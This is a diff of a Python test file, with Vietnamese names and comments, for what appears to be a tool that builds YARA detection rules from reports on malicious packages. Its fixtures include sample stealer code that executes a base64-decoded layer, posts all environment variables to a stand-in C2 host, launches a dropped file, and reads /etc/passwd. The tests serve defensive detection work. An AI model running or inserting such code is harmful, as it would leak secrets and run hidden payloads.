@@ -13,13 +13,20 @@ from eval.metrics import _yara_compare
 from tools.registry import Registry, ToolResult, tool_config_from
 
 URL = "http://beacon.c2-test.xyz/c"
-CODE = f"exec(base64.b64decode(blob)); requests.post('{URL}', data=dict(os.environ))\n"
+CODE = f"""import base64, os, requests
+goi_ve = '{URL}'
+du_lieu = dict(os.environ)
+exec(base64.b64decode(lop_mot))
+requests.post(goi_ve, data=du_lieu)
+tep_tam = os.path.join(thu_muc, ten_may)
+subprocess.Popen([tep_tam, ten_may])
+"""
 
 
 def _report(**kw):
     return {"package": {"name": "x", "version": "1", "sha256": "ab" * 32},
             "family": {"name": "ho_a", "behavior_type": "stealer"}, "iocs": [{"type": "url", "value": URL}],
-            "behaviors": [{"evidence": {"tool": "semgrep_scan", "file": "x.py", "line": 1}}], **kw}
+            "behaviors": [{"evidence": {"tool": "semgrep_scan", "file": "x.py", "line": 5}}], **kw}
 
 
 class FakeReg:
@@ -31,7 +38,7 @@ class FakeReg:
     def call(self, name, inp):
         self.calls.append(inp)
         if inp.get("dataset") == "tune":
-            strict = "and 2 of ($api*)" in inp["rule"]
+            strict = "$near" not in inp["rule"]
             return ToolResult(True, {"dataset": "tune" if self.tune else "eval", "tpr": 1.0, "fpr": 0.0 if strict else 0.2,
                                      "meets_target": strict}, 1)
         return ToolResult(True, {"dataset": "eval", "tpr": 0.5, "fpr": 0.0, "tpr_other": 0.0, "meets_target": False}, 1)
@@ -78,12 +85,37 @@ def test_luat_phai_khop_goi_nguon(tmp_path):
     """Địa chỉ chỉ có trong lớp đã giải mã: luật dựa vào nó không khớp gói nguồn thì phải nới, dù bộ tune báo đạt."""
     class Reg:
         def call(self, name, inp):
-            ok = "3 of ($api*)" in inp["rule"]
+            ok = "$near" in inp["rule"]
             return ToolResult(True, {"dataset": inp.get("dataset", "eval"), "tpr": 1.0, "fpr": 0.0, "meets_target": True, "current_package": {"matched": ok}}, 1)
-    root = _pkg(tmp_path / "p", "exec(base64.b64decode(blob)); requests.post(u, os.environ)\n")
+    root = _pkg(tmp_path / "p", CODE.replace(URL, "an"))
     rep = _report()
     st = run_post_yara(Reg(), rep, root)
-    assert "3 of ($api*)" in rep["yara_rule"] and st["level"] == 2
+    assert st["status"] == "ok" and "$near" in rep["yara_rule"] and "c2-test" not in rep["yara_rule"]
+
+
+def test_khong_dung_chuoi_chung(tmp_path):
+    """Đường dẫn hệ thống, dòng mã chung và lời gọi API không được tự làm nên luật."""
+    from agent.yara_post import collect
+    root = _pkg(tmp_path / "p", "r = subprocess.run(\nopen('/etc/passwd')\nexec(x)\n")
+    rep = _report(iocs=[{"type": "path", "value": "/etc/passwd"}], behaviors=[{"evidence": {"file": "x.py", "line": 1}}])
+    assert collect(rep, root) == {"ioc": [], "code": [], "near": []}
+    assert run_post_yara(FakeReg(), rep, root)["status"] == "skipped"
+
+
+def test_ioc_trong_lop_ma_giau_thay_bang_doan_ma_giau(tmp_path):
+    yara = pytest.importorskip("yara")
+    blob = base64.b64encode(bytes(range(256))).decode()
+    root = _pkg(tmp_path / "p", f"exec(giai('{blob}'))\n")
+    rep = _report(iocs=[{"type": "url", "value": URL, "evidence": {"file": "x.py", "line": 1}}], behaviors=[])
+    rule = build_rule(rep, root, level=0)
+    assert "c2-test" not in rule and yara.compile(source=rule).match(data=(root / "x.py").read_bytes())
+
+
+def test_file_dai_khong_lay_dong_xung_quanh(tmp_path):
+    """Gói giả mạo chép cả thư viện thật: dòng quanh chỗ độc là mã sạch, đưa vào luật thì bắt nhầm gói thật."""
+    from agent.yara_post import collect
+    root = _pkg(tmp_path / "p", CODE + "".join(f"bien_{i} = ham_thu_vien({i})\n" for i in range(400)))
+    assert collect(_report(), root)["near"] == []
 
 
 def test_real_yara_matches_encoded_ioc():
@@ -97,10 +129,10 @@ def test_real_yara_matches_encoded_ioc():
 
 def test_real_yara_all_levels_compile(tmp_path):
     yara = pytest.importorskip("yara")
-    root = _pkg(tmp_path / "p", "exec(\"dữ liệu\\x41\")\t; requests.post(u, os.environ)\n")
+    root = _pkg(tmp_path / "p", CODE + "exec(\"dữ liệu\\x41\")\t; requests.post(u, os.environ)\n")
     for level in range(3):
         rule = build_rule(_report(), root, level=level)
-        assert yara.compile(source=rule, includes=False).match(data=(root / "x.py").read_bytes() + URL.encode()), rule
+        assert yara.compile(source=rule, includes=False).match(data=(root / "x.py").read_bytes()), rule
 
 
 def test_real_tool_uses_separate_sets(tmp_path):
